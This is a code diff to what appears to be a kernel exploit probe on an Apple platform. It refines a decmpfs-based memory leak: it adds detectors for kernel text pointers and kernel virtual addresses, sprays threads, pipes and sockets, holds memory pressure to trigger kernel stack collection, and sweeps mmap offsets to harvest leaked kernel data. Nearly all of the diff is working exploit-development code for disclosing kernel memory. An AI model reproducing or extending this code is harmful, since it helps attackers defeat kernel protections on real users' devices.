@@ -74,6 +74,15 @@ static int DecPtrClass(uint64_t q) {
     return 3;                     /* other kernel VA */
 }
 
+static int DecIsTextPtr(uint64_t q) {
+    uint32_t hi = (uint32_t)((q >> 32) & 0xffff);
+    return (hi >= 0xfff0 && hi <= 0xfff3) && (q & 7) == 0 && q != 0;
+}
+static int DecIsFullKva(uint64_t q) {
+    uint32_t hi = (uint32_t)((q >> 32) & 0xffff);
+    return (q >> 48) == 0xffff && hi >= 0xffdc && hi <= 0xfffb && q != ~0ULL;
+}
+
 static int DecCountMarker(const uint8_t *p, size_t n) {
     int c = 0;
     for (size_t i = 0; i + 8 <= n; ) {
@@ -160,6 +169,7 @@ static void DecOneRound(const char *phase, int it, uint8_t *m, NSString *docs, D
     size_t n = DEC_CHUNK - 16;
     uint64_t nz = 0;
     uint64_t ckva = 0, cimg = 0, cheap = 0, coth = 0, cpac = 0, cal = 0;
+    uint64_t ctp = 0, cff = 0;
     uint64_t pf[3] = {0, 0, 0};
     for (size_t k = 0; k < n; k++) if (leak[k]) nz++;
     for (size_t k = 0; k + 8 <= n; k += 8) {
@@ -172,6 +182,8 @@ static void DecOneRound(const char *phase, int it, uint8_t *m, NSString *docs, D
         else coth++;
         if ((q >> 48) != 0xffff) cpac++;
         if ((q & 7) == 0) cal++;
+        if (DecIsTextPtr(q)) ctp++;
+        if (DecIsFullKva(q)) cff++;
         if (pf[0] == 0) pf[0] = q;
         else if (pf[1] == 0 && q != pf[0]) pf[1] = q;
         else if (pf[2] == 0 && q != pf[0] && q != pf[1]) pf[2] = q;
@@ -181,14 +193,15 @@ static void DecOneRound(const char *phase, int it, uint8_t *m, NSString *docs, D
     int sanity_bb = (m[DEC_CHUNK + 1] == 0xBB);
     int own_fill  = (leak[0] == 0xBB && leak[1] == 0xBB && leak[2] == 0xBB && leak[3] == 0xBB);
 
-    [[ProbeLog shared] log:@"decmpfs: %s it=%d nz=%llu kva=%llu img=%llu heap=%llu oth=%llu pac=%llu al=%llu mk=%d aa=%d bb=%d head=%08x",
+    [[ProbeLog shared] log:@"decmpfs: %s it=%d nz=%llu kva=%llu img=%llu heap=%llu oth=%llu pac=%llu al=%llu tp=%llu ff=%llu mk=%d aa=%d bb=%d head=%08x",
         phase, it, (unsigned long long)nz, (unsigned long long)ckva,
         (unsigned long long)cimg, (unsigned long long)cheap, (unsigned long long)coth,
         (unsigned long long)cpac, (unsigned long long)cal,
+        (unsigned long long)ctp, (unsigned long long)cff,
         mk, sanity_aa, sanity_bb,
         (unsigned)(leak[0] | leak[1]<<8 | leak[2]<<16 | leak[3]<<24)];
 
-    if (ckva > 0 && st->klog < 30) {
+    if ((ctp + cff) > 0 || (ckva > 0 && st->klog < 30)) {
         st->klog++;
         [[ProbeLog shared] log:@"decmpfs: %s it=%d ptrs 0x%016llx 0x%016llx 0x%016llx", phase, it,
             (unsigned long long)pf[0], (unsigned long long)pf[1], (unsigned long long)pf[2]];
@@ -198,6 +211,7 @@ static void DecOneRound(const char *phase, int it, uint8_t *m, NSString *docs, D
     st->pac += cpac; st->al += cal; st->marker += (uint64_t)mk;
 
     int save = 0;
+    if ((ctp + cff) > 0 && st->saved < 30) save = 1;
     if (mk > 0 && st->saved < 30) save = 1;
     if (ckva > 0 && st->saved < 20) save = 1;
     if ((!own_fill && nz > 256) && st->saved < 10) save = 1;
@@ -227,13 +241,46 @@ static int SprayPipeCall(void) { return SprayPipes(8); }
 static int SprayThreadCall(void) { return SprayThreads(128); }
 static int SpraySocketCall(void) { return SpraySockets(8); }
 
-// Force the pageout-GC thread to wake (it is the only caller of stack_collect).
-static void DecPressure(size_t mb) {
+// Keep the pressure mapped (do NOT munmap): pageout scanner keeps working,
+// pageout GC wakes every second, stack_collect every 5 s tick.
+static uint8_t *DecHoldPressure(size_t mb) {
     size_t sz = mb * 1024 * 1024;
     uint8_t *q = mmap(NULL, sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANON, -1, 0);
-    if (q == MAP_FAILED) return;
-    for (size_t i = 0; i < sz; i += 4096) q[i] = (uint8_t)(i >> 12);
-    munmap(q, sz);
+    if (q == MAP_FAILED) return NULL;
+    for (size_t i = 0; i < sz; i += 4096) q[i] = 0x5A;
+    return q;
+}
+
+static void DecDrip(const char *phase, uint8_t *m, NSString *docs, DecStats *st,
+                    int iters, useconds_t gap_us, int per_iter) {
+    static int itno;
+    for (int i = 0; i < iters; i++) {
+        usleep(gap_us);
+        for (int j = 0; j < per_iter; j++) DecOneRound(phase, itno++, m, docs, st);
+    }
+}
+
+static void DecSkipSweep(int fd, NSString *docs) {
+    (void)docs;
+    for (int k = 0; k < 16; k++) {
+        off_t off = (off_t)k * 4096;
+        uint8_t *q = mmap(NULL, DEC_CHUNK, PROT_READ, MAP_SHARED, fd, off);
+        if (q == MAP_FAILED) { [[ProbeLog shared] log:@"decmpfs: pA skip=0x%llx mmap fail errno=%d", (long long)off, errno]; continue; }
+        madvise(q, DEC_CHUNK, MADV_WILLNEED);
+        volatile uint8_t t = q[0]; (void)t;
+        uint64_t nz = 0, na = 0, nb = 0; int pnz[16]; memset(pnz, 0, sizeof pnz);
+        for (int pg = 0; pg < 16; pg++) {
+            int c = 0;
+            for (int i = 0; i < 4096; i++) { uint8_t b = q[pg*4096+i]; if (b) c++; }
+            pnz[pg] = c; nz += (uint64_t)c;
+            for (int i = 0; i < 4096; i++) { if (q[pg*4096+i] == 0xBB) nb++; if (q[pg*4096+i] == 0xAA) na++; }
+        }
+        [[ProbeLog shared] log:@"decmpfs: pA skip=0x%llx nz=%llu aa=%llu bb=%llu pnz=%d,%d,%d,%d",
+            (long long)off, (unsigned long long)nz, (unsigned long long)na, (unsigned long long)nb,
+            pnz[0], pnz[1], pnz[2], pnz[3]];
+        msync(q, DEC_CHUNK, MS_INVALIDATE);
+        munmap(q, DEC_CHUNK);
+    }
 }
 
 // ---------------- entry -----------------------------------------------------
@@ -288,22 +335,33 @@ void ProbeDecmpfs(void) {
         (unsigned long long)st.marker, st.saved];
     memset(&st, 0, sizeof st);
 
-    // p5: thread stacks. stack_collect() is only called by the pageout GC
-    // thread, and only after compute_stack_target() has run (period 5 s).
-    // So: 512 threads -> join -> sleep 7 s -> pressure to wake pageout -> leak.
-    for (int rep = 0; rep < 3; rep++) {
-        int got = SprayThreads(512);
-        [[ProbeLog shared] log:@"decmpfs: p5 rep=%d threads=%d sleep 7s", rep, got];
-        usleep(7000000);
-        DecPressure(512);
-        [[ProbeLog shared] log:@"decmpfs: p5 rep=%d pressure 512MB done", rep];
-        usleep(500000);
-        DecRoundsPlain("p5", m, 16, docs, &st);
-    }
-    [[ProbeLog shared] log:@"decmpfs: phase p5 done kva=%llu img=%llu heap=%llu mk=%llu saved=%d",
-        (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap,
-        (unsigned long long)st.marker, st.saved];
+    // pA: skip sweep (mmap at 4K offsets -> uplPos & 0xffff != 0)
+    DecSkipSweep(fd, docs);
+
+    // pB: threads + no pressure, 30 s drip
+    int gotB = SprayThreads(384);
+    [[ProbeLog shared] log:@"decmpfs: pB threads=%d no-pressure drip 30s", gotB];
+    DecDrip("pB", m, docs, &st, 50, 600000, 2);
+    [[ProbeLog shared] log:@"decmpfs: phase pB done kva=%llu img=%llu heap=%llu saved=%d",
+        (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap, st.saved];
     memset(&st, 0, sizeof st);
+
+    // pC: hold 192MB pressure (never munmap until the end), threads, 42 s drip
+    uint8_t *hold = DecHoldPressure(192);
+    [[ProbeLog shared] log:@"decmpfs: pC hold=%p", hold];
+    int gotC = SprayThreads(384);
+    [[ProbeLog shared] log:@"decmpfs: pC threads=%d pressure-held drip 42s", gotC];
+    DecDrip("pC", m, docs, &st, 60, 700000, 2);
+    [[ProbeLog shared] log:@"decmpfs: phase pC done kva=%llu img=%llu heap=%llu saved=%d",
+        (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap, st.saved];
+    if (hold) munmap(hold, 192u << 20);
+    memset(&st, 0, sizeof st);
+
+    // pD: wash the zero-page flood with pipe markers, then a short drip
+    DecRoundsLockstep("pD", m, 6, docs, &st, SprayPipeCall);
+    DecDrip("pD", m, docs, &st, 8, 300000, 1);
+    [[ProbeLog shared] log:@"decmpfs: phase pD done kva=%llu img=%llu heap=%llu saved=%d",
+        (unsigned long long)st.kva, (unsigned long long)st.img, (unsigned long long)st.heap, st.saved];
 
     munmap(m, DEC_SIZE);
     close(fd);
